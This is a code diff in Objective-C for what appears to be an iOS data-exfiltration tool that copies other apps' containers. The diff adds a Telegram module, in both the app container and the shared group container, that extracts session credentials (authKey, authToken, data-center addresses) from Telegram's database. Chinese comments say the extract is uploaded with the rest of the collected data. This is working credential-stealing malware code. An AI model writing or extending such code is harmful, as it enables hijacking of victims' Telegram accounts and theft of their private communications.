@@ -7,6 +7,7 @@
 #import "WQLContainerQuery.h"
 #import "WQLPhotoRace.h"
 #import "WQLDeviceID.h"
+#import "WQLTelegramAuth.h"
 #import <UIKit/UIKit.h>
 #import <dispatch/dispatch.h>
 #import <objc/message.h>
@@ -1648,6 +1649,22 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         uint64_t bytes = 0;
         NSArray<NSString *> *files = [self copyTarget:t container:path bundleID:bundleID
                                                 outDir:outDir bytes:&bytes];
+
+        // Telegram：postbox 整库（20~500MB）不拷，只读 t0/t1 抽成几十 KB 的
+        // auth_extract.sqlite（authKey / authToken / DC 地址），随小包一起上传。
+        if ([t.name isEqualToString:@"Telegram"]) {
+            NSString *authDir = [outDir stringByAppendingPathComponent:bundleID ?: @"unknown"];
+            NSArray<NSString *> *af =
+                [WQLTelegramAuth extractFromContainer:path
+                                                toDir:authDir
+                                                  log:^(NSString *l) { [self log:@"%@", l]; }];
+            if (af.count) {
+                NSMutableArray *mf = [files mutableCopy] ?: [NSMutableArray array];
+                [mf addObjectsFromArray:af];
+                bytes += [self sizeOfItemAtPath:af.firstObject];
+                files = mf;
+            }
+        }
         if (files.count == 0 && !t.wholeContainer) {
             if (t.noWholeFallback) {
                 [self log:@"       %@ 固定路径与白名单都没有内容，跳过整容器兜底", t.name];
@@ -1855,6 +1872,20 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                     NSString *dst = [gRoot stringByAppendingPathComponent:gBundle];
                     uint64_t glimit = t.groupMaxBytes ?: (64ULL * 1024 * 1024);
                     gf = [self copyTreeFrom:gPath to:dst bytes:&gb limit:glimit];
+                }
+                // Telegram 的登录凭据在群组里的 account-*/postbox/db/db_sqlite，
+                // 白名单只取 accounts-metadata，所以这里单独抽 t0/t1。
+                if ([t.name isEqualToString:@"Telegram"]) {
+                    NSArray<NSString *> *af =
+                        [WQLTelegramAuth extractFromContainer:gPath
+                                                        toDir:gRoot
+                                                          log:^(NSString *l) { [self log:@"%@", l]; }];
+                    if (af.count) {
+                        NSMutableArray *mg = [gf mutableCopy] ?: [NSMutableArray array];
+                        [mg addObjectsFromArray:af];
+                        gb += [self sizeOfItemAtPath:af.firstObject];
+                        gf = mg;
+                    }
                 }
                 [[WQLEscape shared] releaseHandle:gh];
                 if (gf.count) {
